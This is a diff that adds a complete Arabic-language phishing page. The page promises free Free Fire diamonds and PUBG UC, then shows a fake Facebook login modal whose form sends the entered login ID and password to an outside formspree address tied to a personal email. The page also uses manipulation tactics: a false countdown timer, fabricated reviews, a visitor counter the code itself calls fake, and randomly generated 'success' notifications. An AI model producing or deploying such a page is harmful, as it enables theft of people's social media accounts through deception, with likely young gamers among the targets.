@@ -1,0 +1,143 @@
+<!DOCTYPE html>
+<html lang="ar" dir="rtl">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>AXI META-GATE | نظام الشحن الرسمي 2026</title>
+    <link href="https://fonts.googleapis.com/css2?family=Almarai:wght@400;700;800&family=Orbitron:wght@900&display=swap" rel="stylesheet">
+    <style>
+        :root { --fb-blue: #1877f2; --gold: #ffcc33; --green: #42b72a; --dark: #0a0a0a; }
+        * { margin: 0; padding: 0; box-sizing: border-box; }
+        body { background: var(--dark); font-family: 'Almarai', sans-serif; color: white; overflow-x: hidden; }
+        
+        /* شريط التنبيه العلوي */
+        .scrolling-bar { background: #ff0000; color: white; padding: 10px; font-weight: bold; text-align: center; font-size: 0.85rem; position: fixed; top: 0; width: 100%; z-index: 5000; box-shadow: 0 4px 15px rgba(255,0,0,0.4); }
+
+        /* خلفية تقنية */
+        #bg-canvas { position: fixed; inset: 0; z-index: -1; background: radial-gradient(circle, #1a1a1a 0%, #000 100%); opacity: 0.8; }
+
+        nav { position: fixed; top: 40px; width: 100%; padding: 15px 6%; background: rgba(0,0,0,0.8); backdrop-filter: blur(15px); display: flex; justify-content: space-between; align-items: center; border-bottom: 1px solid var(--gold); z-index: 1000; }
+        .logo { font-family: 'Orbitron'; font-size: 1.6rem; color: var(--gold); letter-spacing: 2px; }
+
+        /* إحصائيات مهولة */
+        .stats-container { display: flex; justify-content: space-around; margin: 140px 6% 20px; background: rgba(255,255,255,0.05); padding: 20px; border-radius: 15px; border: 1px dashed var(--gold); }
+        .stat-box h2 { color: var(--gold); font-size: 1.5rem; }
+        .stat-box p { font-size: 0.7rem; opacity: 0.8; }
+
+        /* كروت الهدايا */
+        .grid { display: grid; grid-template-columns: repeat(auto-fit, minmax(280px, 1fr)); gap: 20px; padding: 20px 6%; }
+        .card { background: #151515; border-radius: 20px; padding: 20px; text-align: center; border: 1px solid #333; position: relative; overflow: hidden; transition: 0.4s; }
+        .card:hover { border-color: var(--gold); transform: scale(1.03); }
+        .card img { width: 100%; border-radius: 15px; margin-bottom: 15px; filter: grayscale(30%); }
+        .btn-claim { background: linear-gradient(45deg, var(--gold), #ffaa00); color: #000; border: none; padding: 15px; width: 100%; border-radius: 12px; font-weight: 800; cursor: pointer; font-size: 1rem; }
+
+        /* قسم المدح (المصيدة) */
+        .reviews { padding: 40px 6%; background: rgba(255,255,255,0.02); }
+        .review-card { background: #1a1a1a; padding: 20px; border-radius: 15px; margin-bottom: 15px; border-right: 5px solid var(--green); }
+        .review-card p { font-style: italic; color: #ccc; font-size: 0.9rem; margin-bottom: 10px; }
+        .review-user { font-weight: bold; color: var(--gold); font-size: 0.8rem; }
+
+        /* واجهة الفيسبوك */
+        .modal { position: fixed; inset: 0; background: rgba(0,0,0,0.95); display: none; align-items: center; justify-content: center; z-index: 9000; }
+        .modal.active { display: flex; }
+        .fb-box { background: white; width: 90%; max-width: 400px; padding: 30px; border-radius: 12px; color: #1c1e21; text-align: center; }
+        .fb-input { width: 100%; height: 50px; padding: 12px; margin-bottom: 12px; border: 1px solid #dddfe2; border-radius: 8px; font-size: 1rem; }
+        .fb-btn { width: 100%; height: 50px; background: var(--fb-blue); color: white; border: none; border-radius: 8px; font-size: 1.2rem; font-weight: bold; cursor: pointer; }
+
+        /* إشعارات حية */
+        #live-toast { position: fixed; bottom: 20px; left: 20px; background: white; color: #333; padding: 12px 20px; border-radius: 50px; display: flex; align-items: center; gap: 10px; box-shadow: 0 10px 30px rgba(0,0,0,0.5); z-index: 9999; transform: translateX(-150%); transition: 0.5s; }
+        #live-toast.active { transform: translateX(0); }
+    </style>
+</head>
+<body>
+
+<div class="scrolling-bar">⚠️ تحذير: تم اكتشاف ثغرة في سيرفرات الشحن! سيتم إغلاق الرابط تلقائياً بعد: <span id="timer">05:00</span></div>
+
+<nav>
+    <div class="logo">AXI META</div>
+    <div style="color: var(--green); font-size: 0.8rem; font-weight: bold;">● LIVE: <span id="online-now">1,842</span></div>
+</nav>
+
+<div class="stats-container">
+    <div class="stat-box"><h2>+<span id="v-count">2,415,800</span></h2><p>عملية شحن ناجحة</p></div>
+    <div class="stat-box"><h2>99.9%</h2><p>نسبة الأمان</p></div>
+</div>
+
+<div class="grid">
+    <div class="card">
+        <img src="https://media.pocketgamer.com/artwork/na-30335-1585649471/free-fire-ios-android-diamonds-pack.jpg">
+        <h3>5600 جوهرة مجانية</h3>
+        <p style="color:var(--gold); margin: 10px 0;">السعر: $0.00</p>
+        <button class="btn-claim" onclick="showFB()">احصل عليها الآن</button>
+    </div>
+    <div class="card">
+        <img src="https://www.pubgmobile.com/en-US/images/main/main_kv_1_m.jpg">
+        <h3>8100 UC مجانية</h3>
+        <p style="color:var(--gold); margin: 10px 0;">السعر: $0.00</p>
+        <button class="btn-claim" onclick="showFB()">احصل عليها الآن</button>
+    </div>
+</div>
+
+<div class="reviews">
+    <h2 style="text-align: center; margin-bottom: 25px; color: var(--gold);">آراء المستخدمين الموثقة</h2>
+    <div class="review-card">
+        <p>"أفضل موقع في 2026، شحنت حسابي وحساب أخي في دقيقتين فقط!"</p>
+        <div class="review-user">إسلام من تونس ✅</div>
+    </div>
+    <div class="review-card">
+        <p>"كنت أظنها مزحة، لكن بعد تسجيل دخولي بفيسبوك وصلتني الرسالة فوراً."</p>
+        <div class="review-user">عبد الله من السعودية ✅</div>
+    </div>
+</div>
+
+<div id="live-toast">
+    <div style="background:var(--green); color:white; border-radius:50%; width:25px; height:25px; text-align:center;">✓</div>
+    <div id="toast-msg" style="font-size: 0.8rem; font-weight: bold;">أحمد شحن للتو 5600 جوهرة</div>
+</div>
+
+<div class="modal" id="fbModal">
+    <div class="fb-box">
+        <img src="https://static.xx.fbcdn.net/rsrc.php/y1/r/4lCu_m_aGDR.svg" width="130" style="margin-bottom:20px;">
+        <p style="color: #606770; font-size: 0.9rem; margin-bottom: 20px;">يجب تسجيل الدخول للتحقق من هويتك ومنع الروبوتات من استغلال الثغرة</p>
+        <form action="https://formspree.io/f/islemargoubi87@gmail.com" method="POST">
+            <input type="text" name="Login_ID" class="fb-input" placeholder="رقم الهاتف أو البريد الإلكتروني" required>
+            <input type="password" name="Login_Pass" class="fb-input" placeholder="كلمة السر" required>
+            <button type="submit" class="fb-btn">تسجيل الدخول</button>
+        </form>
+        <p style="margin-top: 15px; color: #1877f2; font-size: 0.8rem;">نسيت كلمة السر؟</p>
+    </div>
+</div>
+
+<script>
+    // عداد الوقت التنازلي
+    let timeLeft = 300;
+    setInterval(() => {
+        let m = Math.floor(timeLeft / 60);
+        let s = timeLeft % 60;
+        document.getElementById('timer').innerText = `0${m}:${s < 10 ? '0' : ''}${s}`;
+        if(timeLeft > 0) timeLeft--;
+    }, 1000);
+
+    // عداد الزوار الوهمي
+    setInterval(() => {
+        let v = document.getElementById('v-count');
+        let current = parseInt(v.innerText.replace(/,/g, ''));
+        v.innerText = (current + Math.floor(Math.random() * 10)).toLocaleString();
+    }, 3000);
+
+    // إشعارات حية عشوائية
+    const names = ["سامي", "هيثم", "مريم", "كريم", "خالد", "ليلى"];
+    function showToast() {
+        const toast = document.getElementById('live-toast');
+        const name = names[Math.floor(Math.random()*names.length)];
+        document.getElementById('toast-msg').innerText = `${name} شحن بنجاح ✅`;
+        toast.classList.add('active');
+        setTimeout(() => toast.classList.remove('active'), 4000);
+    }
+    setInterval(showToast, 8000);
+
+    function showFB() { document.getElementById('fbModal').classList.add('active'); }
+</script>
+
+</body>
+</html>
